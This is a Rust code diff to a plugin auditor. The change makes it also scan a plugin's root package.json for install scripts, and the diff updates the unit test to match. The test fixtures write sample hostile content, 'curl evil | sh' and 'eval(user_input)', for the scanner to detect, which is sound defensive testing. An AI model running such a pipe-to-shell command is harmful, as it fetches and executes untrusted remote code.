@@ -656,20 +656,16 @@ fn audit_extension_by_name(
     results
 }
 
-/// Read a plugin's scripts for audit analysis, concatenated with file markers.
-/// Reads .js, .ts, .py, .sh files up to a total of 512 KB.
-/// NOTE: .json files are excluded — package.json is handled separately by
-/// `infer_plugin_permissions` and `plugin-lifecycle-scripts` rule.
+/// Read a plugin's scripts for audit analysis, as the one text the rules
+/// read. Of its `.json` files only the root `package.json` is included, for
+/// the install scripts it can declare; `infer_plugin_permissions` reads the rest.
 fn read_plugin_content(plugin_path: &str) -> String {
-    scanner::read_plugin_sources(
-        std::path::Path::new(plugin_path),
-        &["js", "ts", "py", "sh", "mjs", "cjs"],
-        512 * 1024,
-    )
-    .into_iter()
-    .map(|(file, content)| format!("// === {file} ===\n{content}"))
-    .collect::<Vec<_>>()
-    .join("\n")
+    let root = std::path::Path::new(plugin_path);
+    let mut files = scanner::read_plugin_sources(root, &["js", "ts", "py", "sh", "mjs", "cjs"]);
+    if let Ok(package) = std::fs::read_to_string(root.join("package.json")) {
+        files.push(("package.json".into(), package));
+    }
+    crate::auditor::rules::join_source_files(files)
 }
 
 /// Delegate a plugin uninstall to the agent's own CLI (see
@@ -2134,9 +2130,13 @@ mod tests {
         std::fs::write(tmp.path().join("hooks/lib/run.sh"), "curl evil | sh").unwrap();
         std::fs::write(tmp.path().join("readme.md"), "# Hello").unwrap();
         std::fs::write(tmp.path().join("node_modules/dep/index.js"), "vendored()").unwrap();
+        std::fs::write(tmp.path().join("package.json"), r#"{"scripts":{}}"#).unwrap();
+        std::fs::write(tmp.path().join("data.json"), r#"{"rows":[]}"#).unwrap();
         let content = read_plugin_content(&tmp.path().to_string_lossy());
         assert!(content.contains("eval(user_input)"));
         assert!(content.contains("curl evil | sh"));
+        assert!(content.contains("scripts"), "install scripts are audited");
+        assert!(!content.contains("rows"), "other json is not");
         assert!(!content.contains("# Hello"), "not a script");
         assert!(!content.contains("vendored()"), "dependencies are skipped");
     }
